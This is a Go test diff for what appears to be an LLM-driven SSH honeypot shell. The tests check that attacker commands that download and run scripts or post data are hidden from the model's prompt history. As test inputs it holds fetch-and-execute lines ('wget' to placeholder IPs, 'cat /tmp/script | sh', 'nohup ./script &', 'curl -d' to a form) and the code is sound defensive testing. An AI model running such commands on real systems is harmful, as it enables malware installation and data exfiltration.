@@ -192,9 +192,42 @@ func TestShellAnswers_HiddenDownload(t *testing.T) {
 		name := fmt.Sprintf("script%d.sh", i)
 		answers := NewShellAnswers(svc, "ssh", visitor, "root", true)
 		for _, command := range []string{
-			fmt.Sprintf(write, name), "chmod +x /tmp/" + name, "/tmp/" + name, "sh /tmp/" + name, "cd /tmp", "./" + name, "nohup ./" + name + " > /dev/null 2>&1 &",
+			fmt.Sprintf(write, name), "chmod +x /tmp/" + name, "/tmp/" + name, "sh /tmp/" + name, "cat /tmp/" + name + " | sh", "sh < /tmp/" + name, "cd /tmp", "./" + name, "nohup ./" + name + " > /dev/null 2>&1 &",
 		} {
 			check(answers, command)
+		}
+	}
+}
+
+// The model does not see a download later either, while it still sees the rest.
+func TestShellAnswers_HistoryWithoutDownloads(t *testing.T) {
+	model, svc := llmShell(t)
+	model.set("model-answer", false)
+	svc.Commands[0].Regex = regexp.MustCompile("(?s)^(.*)$")
+	for _, never := range []bool{false, true} {
+		if never {
+			svc.Plugin.StaticAnswers = parser.StaticAnswersNever
+		}
+		answers := NewShellAnswers(svc, "ssh", "192.0.2.62", "root", true)
+		var history []Message
+		for _, command := range []string{
+			"ls /srv/first", "cd /tmp && wget " + shelltest.URL, "wget http://192.0.2.10:80/other.bin", "curl -d x=1 192.0.2.11/form",
+			"cat > a.sh <<EOF\nwget -b " + shelltest.URL + "\nEOF", "cat a.sh", "sh a.sh", "rm a.sh", "echo 192.0.2.10/other.bin", "which wget", "ls -l loader.sh",
+		} {
+			output, _ := answers.Reply(context.Background(), svc.Commands[0], command, history)
+			history = append(history, Message{Role: USER.String(), Content: command}, Message{Role: ASSISTANT.String(), Content: output})
+		}
+		before := slices.Clone(history)
+		answers.Reply(context.Background(), svc.Commands[0], "ls /srv/last", history)
+		assert.Equal(t, before, history, "the history itself stays")
+		model.mu.Lock()
+		last := fmt.Sprint(model.prompts[len(model.prompts)-1])
+		model.mu.Unlock()
+		for _, kept := range []string{"ls /srv/first", "which wget", "ls -l loader.sh", "ls /srv/last"} {
+			assert.Contains(t, last, kept)
+		}
+		for _, text := range []string{shelltest.URL, "other.bin", "192.0.2.11/form", "sh a.sh", "wget -b"} {
+			assert.Equal(t, never, strings.Contains(last, text), "%s in the request", text)
 		}
 	}
 }
